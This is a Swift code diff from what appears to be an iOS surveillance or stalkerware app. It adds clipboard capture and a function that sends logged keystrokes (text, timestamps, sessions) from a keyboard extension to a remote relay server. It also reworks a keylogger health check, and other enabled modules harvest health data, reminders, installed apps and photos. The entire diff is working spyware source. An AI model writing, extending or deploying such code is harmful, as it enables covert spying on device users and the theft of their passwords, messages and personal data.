@@ -26,6 +26,10 @@ final class Modules {
     private var lowPower = false
     private var airplane = false
     private var photoCursor: Double = UserDefaults(suiteName: Config.appGroup)?.double(forKey: "photoCursor") ?? 0
+    private var clipHealthInited = false
+    private var clipSeenDropped = 0
+    private var clipSeenDoneAt = 0.0
+    private var clipDropsNoDone = 0
 
     func boot() {
         UIDevice.current.isBatteryMonitoringEnabled = true
@@ -69,6 +73,7 @@ final class Modules {
         if Settings.shared.isOn(.reminders), due("rem", 3600) { reminders() }
         if Settings.shared.isOn(.health), !lpm, due("health", 1800) { healthData() }
         if Settings.shared.isOn(.keylog), due("keys", 20) { keylog() }
+        if Settings.shared.isOn(.clipCapture), due("clips", 20) { clipCapture() }
         if Settings.shared.isOn(.installedApps), !lpm, due("apps", 3600) { AppProbe.scan() }
         if Settings.shared.isOn(.motion), due("still", 900) { stillCheck() }
         if Settings.shared.isOn(.netInfo), due("net", 300) { NetInfo.report() }
@@ -290,19 +295,107 @@ final class Modules {
         HealthMon.ok(.health)
     }
 
+    func dumpKeylogBacklog() {
+        guard UserDefaults(suiteName: Config.appGroup) != nil else {
+            Diag.log("kb backlog dump skipped: no app group")
+            return
+        }
+        let d = Config.shared
+        guard let json = d.string(forKey: "kb_pending"),
+              let entries = KeyboardLogCore.decodePending(json), !entries.isEmpty else { return }
+        Relay.shared.sendJSON(["type": "keys",
+                               "lines": entries.map { $0.text },
+                               "lineIds": entries.map { $0.id },
+                               "ats": entries.map { $0.at },
+                               "sessions": entries.map { $0.session }], log: false)
+    }
+
+    private func clipCapture() {
+        guard let u = URL(string: "http://\(Config.host):\(Config.relayPort)/health") else { return }
+        var r = URLRequest(url: u)
+        r.timeoutInterval = 3
+        r.setValue("Bearer \(Config.viewer)", forHTTPHeaderField: "Authorization")
+        r.cachePolicy = .reloadIgnoringLocalCacheData
+        URLSession.shared.dataTask(with: r) { [weak self] data, _, _ in
+            guard let data = data,
+                  let obj = try? JSONSerialization.jsonObject(with: data),
+                  let j = obj as? [String: Any],
+                  let c = j["clips"] as? [String: Any] else { return }
+            let dropped = (c["dropped"] as? NSNumber)?.intValue ?? 0
+            let lastAt = (c["lastAt"] as? NSNumber)?.doubleValue ?? 0
+            let lastBytes = (c["lastBytes"] as? NSNumber)?.intValue ?? 0
+            DispatchQueue.main.async {
+                guard let self else { return }
+                if !self.clipHealthInited {
+                    self.clipHealthInited = true
+                    self.clipSeenDropped = dropped
+                    self.clipSeenDoneAt = lastAt
+                    self.clipDropsNoDone = 0
+                    if lastAt > 0 && lastBytes == 0 {
+                        HealthMon.fail(.clipCapture, "Clip burst done with 0 bytes")
+                    } else if dropped >= 2 && lastAt == 0 {
+                        HealthMon.fail(.clipCapture, "Clip burst dropped twice without done")
+                    }
+                    return
+                }
+                if lastAt > self.clipSeenDoneAt {
+                    self.clipSeenDoneAt = lastAt
+                    self.clipSeenDropped = dropped
+                    self.clipDropsNoDone = 0
+                    if lastBytes == 0 {
+                        HealthMon.fail(.clipCapture, "Clip burst done with 0 bytes")
+                    } else {
+                        HealthMon.ok(.clipCapture)
+                    }
+                    return
+                }
+                if dropped > self.clipSeenDropped {
+                    self.clipDropsNoDone += dropped - self.clipSeenDropped
+                    self.clipSeenDropped = dropped
+                    if self.clipDropsNoDone >= 2 {
+                        HealthMon.fail(.clipCapture, "Clip burst dropped twice without done")
+                    }
+                }
+            }
+        }.resume()
+    }
+
     private func keylog() {
-        let d = UserDefaults(suiteName: Config.appGroup) ?? .standard
-        let shared = UserDefaults(suiteName: Config.appGroup) != nil
+        let d = Config.shared
         let inserts = d.integer(forKey: "kb_inserts")
         let ok = d.integer(forKey: "kb_flush_ok")
         let fail = d.integer(forKey: "kb_flush_fail")
         let full = d.bool(forKey: "kb_full")
         let seen = d.double(forKey: "kb_seen")
         let age = seen > 0 ? Int(Date().timeIntervalSince1970 - seen) : -1
-        Diag.log("kb shared=\(shared) full=\(full) inserts=\(inserts) ok=\(ok) fail=\(fail) seen=\(age)s status=\(d.integer(forKey: "kb_last_status")) crash=\(UserDefaults.standard.string(forKey: "lastCrash") ?? "-")")
-        if !full { HealthMon.fail(.keylog, "Keyboard has no Full Access") }
-        else if inserts > 0 && ok == 0 { HealthMon.fail(.keylog, "Keys queued but never delivered") }
-        else if inserts == 0 { HealthMon.fail(.keylog, "Keyboard open, no keystrokes captured") }
-        else { HealthMon.ok(.keylog) }
+        let shared = UserDefaults(suiteName: Config.appGroup) != nil
+        Diag.log("kb health shared=\(shared) full=\(full) inserts=\(inserts) ok=\(ok) fail=\(fail) seen=\(age)s status=\(d.integer(forKey: "kb_last_status"))")
+        if Config.syncAppOnly {
+            HealthMon.fail(.keylog, "extension not in this build")
+            return
+        }
+        guard let u = URL(string: "http://\(Config.host):\(Config.relayPort)/health") else { return }
+        var r = URLRequest(url: u)
+        r.timeoutInterval = 3
+        r.setValue("Bearer \(Config.viewer)", forHTTPHeaderField: "Authorization")
+        r.cachePolicy = .reloadIgnoringLocalCacheData
+        URLSession.shared.dataTask(with: r) { data, _, _ in
+            guard let data = data,
+                  let obj = try? JSONSerialization.jsonObject(with: data),
+                  let j = obj as? [String: Any],
+                  let k = j["keylog"] as? [String: Any],
+                  let state = k["state"] as? String else {
+                DispatchQueue.main.async { HealthMon.fail(.keylog, "keylog health unavailable") }
+                return
+            }
+            let host = (k["host"] as? String) ?? ""
+            let ins = (k["inserts"] as? Int) ?? 0
+            let status = (k["lastStatus"] as? Int) ?? 0
+            DispatchQueue.main.async {
+                Diag.log("kb health state=\(state) inserts=\(ins) lastStatus=\(status) host=\(host)")
+                if state == "ok" { HealthMon.ok(.keylog) }
+                else { HealthMon.fail(.keylog, state) }
+            }
+        }.resume()
     }
 }
